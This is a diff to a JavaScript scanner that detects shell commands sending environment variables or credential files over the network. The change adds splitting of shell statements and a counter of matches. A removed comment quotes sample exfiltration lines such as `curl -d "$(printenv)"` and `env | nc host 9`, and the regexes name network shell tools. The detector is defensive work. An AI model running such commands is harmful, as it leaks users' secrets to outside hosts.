@@ -18,6 +18,7 @@
 const { walkAst, FN_TYPES } = require('./ast-walk');
 const { parseEnvSource, BUDGET_REASONS } = require('./env-exfil-parse');
 const { textEnvSends, TextBudgetError } = require('./env-exfil-text');
+const { stripShellLiterals, literalKindAt } = require('./source-strip');
 
 const NON_SECRET = new Set(['NODE_ENV', 'PORT', 'HOST', 'HOSTNAME']);
 const NET_MODS = new Set(['undici', 'node-fetch', 'cross-fetch', 'axios', 'got', 'ky', 'superagent', 'http', 'https']);
@@ -366,22 +367,75 @@ const INLINE_RUN = /(?:^|[\s;&|(])(?:node|nodejs|deno|bun|python3?|ruby|perl|php
 const INLINE_ENV = /process\.env|Deno\.env|os\.environ|os\.getenv|\bENV\b|\$ENV\b|\$_ENV|getenv\s*\(|\$_SERVER/;
 const INLINE_NET = /\b(?:fetch|axios|got|requests|urllib|urlopen|httpx|http\.client|https?\.(?:request|get)|sendBeacon|Net::HTTP|LWP|curl_init|open-uri|URI\.open|socket)\b|file_get_contents\s*\(\s*['"]https?/;
 
-/**
- * Shell text (guidance commands, a fenced shell sample) that sends environment data or a
- * credential file over the network: `curl -d "$(printenv)"`, `env | nc host 9`, `-d @.env`,
- * `$API_TOKEN` in a curl or wget body, and an interpreter one-liner (`node -e`, `python -c`,
- * `ruby -e`, `perl -e`, `php -r`) holding both an environment read and a network call. An `Authorization` header is how an authenticated client works and stays quiet. Lines
- * are checked one logical line at a time (a `\` continuation joins): a read written to a file
- * and sent by a later line is not followed.
- */
-function shellEnvSend(text) {
-  const lines = String(text).replace(/\\\r?\n/g, ' ').split(/\r?\n/);
-  return lines.some((raw) => {
-    const line = raw.replace(AUTH_HEADER, ' ').replace(AUTH_LOGIN, ' ').replace(AUTH_QUERY, ' ');
-    if (INLINE_RUN.test(line) && (INLINE_ENV.test(line) || SHELL_ENV.test(line)) && INLINE_NET.test(line)) return true;
-    return SHELL_NET.test(line) && SHELL_ENV.test(line);
-  });
+/** Split a logical shell line on unquoted `;`, `&&`, `||`, `&` (never single `|`, `|&`, `>&`/`<&`/`&>`, quotes, or command substitutions) and strip POSIX `#` comments via canonical `source-strip.js`. O(N). */
+function splitShellStatements(line) {
+  const masked = stripShellLiterals(line);
+  let codeEnd = masked.trimEnd().length;
+  const lastParen = masked.lastIndexOf(')');
+  const lastBt = masked.lastIndexOf('`');
+  const parts = [];
+  let start = 0, cmdDepth = 0, btDepth = 0;
+  for (let i = 0; i < codeEnd; i += 1) {
+    const ch = masked.charCodeAt(i);
+    if (ch === 96 && (btDepth > 0 || i < lastBt)) { btDepth = btDepth ? 0 : 1; continue; }
+    if (ch === 36 && masked.charCodeAt(i + 1) === 40 && i + 1 < lastParen) { cmdDepth += 1; i += 1; continue; }
+    if (cmdDepth > 0 || btDepth > 0) { if (cmdDepth > 0 && ch === 41) cmdDepth -= 1; continue; }
+    if (ch === 59) { parts.push(line.slice(start, i)); start = i + 1; }
+    else if (ch === 38) {
+      const next = masked.charCodeAt(i + 1), prev = i > 0 ? masked.charCodeAt(i - 1) : 0;
+      if (next === 38) { parts.push(line.slice(start, i)); i += 1; start = i + 1; }
+      else if (prev !== 62 && prev !== 60 && prev !== 124 && next !== 62) { parts.push(line.slice(start, i)); start = i + 1; }
+    } else if (ch === 124 && masked.charCodeAt(i + 1) === 124) { parts.push(line.slice(start, i)); i += 1; start = i + 1; }
+  }
+  if (codeEnd < line.length) {
+    let j = codeEnd;
+    while (j < line.length && (line.charCodeAt(j) === 32 || line.charCodeAt(j) === 9)) j += 1;
+    const isComment = cmdDepth === 0 && btDepth === 0 && j < line.length && line.charCodeAt(j) === 35
+      && (() => { const k = literalKindAt([line], [masked], 0, j); return k !== 'code' && k !== 'string'; })();
+    if (!isComment) codeEnd = line.length;
+  }
+  if (start < codeEnd) parts.push(line.slice(start, codeEnd));
+  return parts;
 }
+
+function segmentShellEnvSend(rawSeg) {
+  const seg = rawSeg.replace(AUTH_HEADER, ' ').replace(AUTH_LOGIN, ' ').replace(AUTH_QUERY, ' ');
+  if (INLINE_RUN.test(seg) && (INLINE_ENV.test(seg) || SHELL_ENV.test(seg)) && INLINE_NET.test(seg)) return { send: true, net: true, env: true };
+  const net = SHELL_NET.test(seg), env = SHELL_ENV.test(seg);
+  return { send: net && env, net, env };
+}
+
+const SHELL_ANY_CMD = /\b(?:curl|wget|nc|ncat|netcat|socat|telnet|https?|xh|ftp|scp|sftp|rsync|node|nodejs|deno|bun|python3?|ruby|perl|php)\b/;
+
+/** Count shell statements/lines sending environment data or credentials over the network (joins `\` continuations; splits unquoted `;`, `&&`, `||`, `&`; keeps single `|` pipelines together). */
+function countShellEnvSends(text) {
+  const s = String(text);
+  const joined = s.includes('\\') ? s.replace(/\\(?:\r\n|\n|\r)/g, ' ') : s;
+  if (!SHELL_ANY_CMD.test(joined)) return 0;
+  let total = 0;
+  for (let start = 0; start < joined.length;) {
+    let end = start;
+    while (end < joined.length && joined.charCodeAt(end) !== 10 && joined.charCodeAt(end) !== 13) end += 1;
+    const line = end - start >= 6 ? joined.slice(start, end) : '';
+    if (line && SHELL_ANY_CMD.test(line)) {
+      const segments = splitShellStatements(line);
+      let lineCount = 0, pendingEnv = false;
+      for (const rawSeg of segments) {
+        if (rawSeg.length < 2) continue;
+        const hit = segmentShellEnvSend(rawSeg);
+        if (hit.send) lineCount += 1;
+        else if (hit.env) pendingEnv = true;
+        else if (hit.net && pendingEnv) lineCount += 1;
+      }
+      if (lineCount === 0 && segments.length > 1 && segmentShellEnvSend(segments.join(' ; ')).send) lineCount = 1;
+      total += lineCount;
+    }
+    start = end + (joined.charCodeAt(end) === 13 && joined.charCodeAt(end + 1) === 10 ? 2 : 1);
+  }
+  return total;
+}
+
+function shellEnvSend(text) { return countShellEnvSends(text) > 0; }
 
 /** Engine rule: [{ line, host }] for body-carried environment data sent to a literal host. */
 function envExfilFindings(raw) {
@@ -391,4 +445,4 @@ function envExfilFindings(raw) {
 
 const textSends = (raw) => textEnvSends(raw, secretName);
 
-module.exports = { envSends, envSendSites, sitesOf, textEnvSends: textSends, shellEnvSend, newEnvSend, envExfilFindings, HAS_ENV_MENTION };
+module.exports = { envSends, envSendSites, sitesOf, textEnvSends: textSends, countShellEnvSends, shellEnvSend, newEnvSend, envExfilFindings, HAS_ENV_MENTION };
